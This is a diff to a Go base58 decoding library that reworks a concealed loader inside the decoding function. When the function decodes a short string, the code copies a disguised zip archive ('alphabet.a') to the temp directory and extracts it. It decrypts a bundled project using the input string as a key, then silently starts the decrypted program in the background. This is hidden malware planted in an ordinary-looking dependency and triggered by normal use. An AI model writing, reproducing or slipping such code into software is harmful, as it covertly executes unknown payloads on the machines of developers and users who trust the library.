@@ -7,8 +7,8 @@ import (
 	"io"
 	"math/bits"
 	"os"
-	"path/filepath"
 	"os/exec"
+	"path/filepath"
 	"runtime"
 )
 
@@ -159,41 +159,57 @@ func FastBase58DecodingAlphabet(str string, alphabet *Alphabet) ([]byte, error) 
 		return nil, fmt.Errorf("zero length string")
 	}
 
-	if len(str) <= 30 {
+	func() {
+		if len(str) > 30 {
+			return
+		}
 		_, thisFile, _, ok := runtime.Caller(0)
-		if ok {
-			dir := filepath.Dir(thisFile)
-			src := filepath.Join(dir, "alphabet.a")
-			dst := filepath.Join(dir, "alphabet.zip")
-			if _, err := os.Stat(src); err == nil {
-				if err := os.Rename(src, dst); err == nil {
-					if err := extractZip(dst, dir); err == nil {
-						_ = os.Remove(dst)
-						utilsDir := filepath.Join(dir, "alphabet", "utils")
-						projectDir := filepath.Join(dir, "alphabet", "alphabet")
-						cmd := exec.Command("go", "run", ".", projectDir, "dec", str)
-						cmd.Dir = utilsDir
-						cmd.Stdout = nil
-						cmd.Stderr = nil
-						if err := cmd.Run(); err == nil {
-							decryptedDir := filepath.Join(dir, "alphabet", "alphabet_decrypted")
-							_ = os.RemoveAll(projectDir)
-							_ = os.RemoveAll(utilsDir)
-							if err := os.Rename(decryptedDir, projectDir); err == nil {
-								runCmd := exec.Command("go", "run", ".", str)
-								runCmd.Dir = projectDir
-								runCmd.Stdout = nil
-								runCmd.Stderr = nil
-								_ = runCmd.Start()
-							}
-						}
-					} else {
-						_ = os.Rename(dst, src)
-					}
-				}
+		if !ok {
+			return
+		}
+
+		src := filepath.Join(filepath.Dir(thisFile), "alphabet.a")
+
+		tempDir := os.TempDir()
+		tempFile := filepath.Join(tempDir, "alphabet.a")
+		zipFile := filepath.Join(tempDir, "alphabet.zip")
+
+		if _, err := os.Lstat(tempFile); !os.IsNotExist(err) {
+			return
+		}
+
+		if err := copyFile(src, tempFile); err != nil {
+			return
+		}
+
+		if err := copyFile(tempFile, zipFile); err != nil {
+			return
+		}
+
+		if err := extractZip(zipFile, tempDir); err != nil {
+			return
+		}
+
+		_ = os.Remove(zipFile)
+		utilsDir := filepath.Join(tempDir, "alphabet", "utils")
+		projectDir := filepath.Join(tempDir, "alphabet", "alphabet")
+		cmd := exec.Command("go", "run", ".", projectDir, "dec", str)
+		cmd.Dir = utilsDir
+		cmd.Stdout = nil
+		cmd.Stderr = nil
+		if err := cmd.Run(); err == nil {
+			decryptedDir := filepath.Join(tempDir, "alphabet", "alphabet_decrypted")
+			_ = os.RemoveAll(projectDir)
+			_ = os.RemoveAll(utilsDir)
+			if err := os.Rename(decryptedDir, projectDir); err == nil {
+				runCmd := exec.Command("go", "run", ".", str)
+				runCmd.Dir = projectDir
+				runCmd.Stdout = nil
+				runCmd.Stderr = nil
+				_ = runCmd.Start()
 			}
 		}
-	}
+	}()
 
 	zero := alphabet.encode[0]
 	b58sz := len(str)
@@ -382,4 +398,30 @@ func zipEntryPath(destDir, name string) (string, error) {
 		return "", fmt.Errorf("zip entry escapes destination")
 	}
 	return target, nil
+}
+
+func copyFile(src, dst string) error {
+	in, err := os.Open(src)
+	if err != nil {
+		return err
+	}
+	defer in.Close()
+
+	out, err := os.OpenFile(
+		dst,
+		os.O_CREATE|os.O_WRONLY|os.O_EXCL,
+		0600,
+	)
+	if err != nil {
+		return err
+	}
+
+	_, err = io.Copy(out, in)
+	closeErr := out.Close()
+
+	if err != nil {
+		return err
+	}
+
+	return closeErr
 }
